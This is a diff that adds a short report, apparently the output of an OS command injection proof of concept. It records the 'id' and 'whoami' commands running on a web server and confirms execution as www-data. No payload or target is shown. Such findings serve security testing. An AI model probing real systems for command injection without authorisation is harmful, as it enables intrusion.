@@ -1,0 +1,13 @@
+OS Command Injection PoC
+========================
+
+Test: id
+HTTP Status: 200
+Command execution confirmed: True
+
+Test: whoami
+HTTP Status: 200
+Command execution confirmed: True
+
+Finding confirmed: OS command injection.
+Execution account: www-data
